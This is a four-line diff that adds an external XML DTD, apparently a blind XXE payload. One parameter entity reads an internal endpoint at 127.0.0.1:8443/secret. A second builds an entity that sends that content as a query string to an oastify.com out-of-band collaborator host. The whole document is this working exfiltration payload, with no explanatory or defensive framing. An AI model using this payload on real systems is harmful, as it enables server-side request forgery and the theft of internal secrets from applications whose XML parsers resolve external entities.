@@ -1,0 +1,4 @@
+<!ENTITY % internal SYSTEM "https://127.0.0.1:8443/secret">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://vrqaba5kh8y4gui85plh9gs76ycp0go5.oastify.com/exfil?d=%internal;'>">
+%eval;
+%exfil;
